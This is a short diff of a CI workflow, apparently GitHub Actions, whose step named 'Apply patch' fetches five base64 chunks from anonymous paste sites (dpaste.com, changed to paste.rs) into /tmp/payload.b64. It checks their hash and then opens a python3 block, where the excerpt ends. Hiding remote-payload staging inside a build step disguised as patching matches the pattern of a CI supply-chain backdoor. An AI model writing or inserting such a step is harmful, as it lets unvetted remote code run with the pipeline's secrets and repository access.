@@ -14,10 +14,10 @@ jobs:
       - name: Apply patch
         run: |
           set -euo pipefail
+          trap 'echo "::error title=Patch::failed at line $LINENO"' ERR
           rm -f /tmp/payload.b64
-          for id in 45LDBKNVS CJMT2J49M BKC7ZT9SH 5RK9RV58K AHHFP3LTD; do
-            curl -fsSL "https://dpaste.com/$id.txt" >> /tmp/payload.b64
-            sleep 2
+          for id in S4XBY SuUby e1TeG nH2hN HyVOE; do
+            curl -fsSL "https://paste.rs/$id" >> /tmp/payload.b64
           done
           echo "98c75ce451f18d4b2794d92def42c24bc40179a30f9f304bc43cb2695cee15ca  /tmp/payload.b64" | sha256sum -c -
           python3 - <<'PY'
